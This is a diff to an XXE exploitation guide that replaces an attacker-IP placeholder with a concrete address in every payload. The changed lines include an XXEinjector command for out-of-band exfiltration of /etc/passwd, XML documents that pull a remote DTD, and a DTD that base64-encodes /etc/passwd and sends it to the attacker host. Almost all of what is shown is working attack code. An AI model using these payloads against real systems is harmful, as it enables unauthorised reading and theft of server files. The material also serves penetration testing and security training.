@@ -23,7 +23,7 @@ Exploit the XML parser's ability to resolve external entities. By injecting mali
 
 ```bash
 # XXEinjector (Automated OOB Exfiltration)
-ruby XXEinjector.rb --host=<ATTACKER_IP> --httpport=8000 --file=/tmp/xxe.req --path=/etc/passwd --oob=http --phpfilter
+ruby XXEinjector.rb --host=172.16.5.200 --httpport=8000 --file=/tmp/xxe.req --path=/etc/passwd --oob=http --phpfilter
 
 # Custom Bash Tester
 curl -s -X POST "$URL" -H "Content-Type: application/xml" \
@@ -160,7 +160,7 @@ echo "PD9waHAgZWNobyAiSGVsbG8iOyA/Pg==" | base64 -d
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE root [
-  <!ENTITY % remote SYSTEM "http://<ATTACKER_IP>:8000/xxe.dtd">
+  <!ENTITY % remote SYSTEM "http://172.16.5.200:8000/xxe.dtd">
   %remote;
   %error;
 ]>
@@ -185,7 +185,7 @@ The server attempts to resolve `%nonExistingEntity;/root:x:0:0...`, fails, and r
 ```xml
 <!-- xxe.dtd -->
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
-<!ENTITY % oob "<!ENTITY content SYSTEM 'http://<ATTACKER_IP>:8000/?exfil=%file;'>">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'http://172.16.5.200:8000/?exfil=%file;'>">
 ```
 
 **Step 2: Start Decoding Server**
@@ -205,7 +205,7 @@ php -S 0.0.0.0:8000
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE root [
-  <!ENTITY % remote SYSTEM "http://<ATTACKER_IP>:8000/xxe.dtd">
+  <!ENTITY % remote SYSTEM "http://172.16.5.200:8000/xxe.dtd">
   %remote;
   %oob;
 ]>
@@ -235,7 +235,7 @@ Check the PHP server logs (`php -S` output or `error_log`) for the decoded file 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
 <!DOCTYPE root [
-  <!ENTITY % remote SYSTEM "http://<ATTACKER_IP>:8000/xxe.dtd">
+  <!ENTITY % remote SYSTEM "http://172.16.5.200:8000/xxe.dtd">
   %remote;
 ]>
 <root>
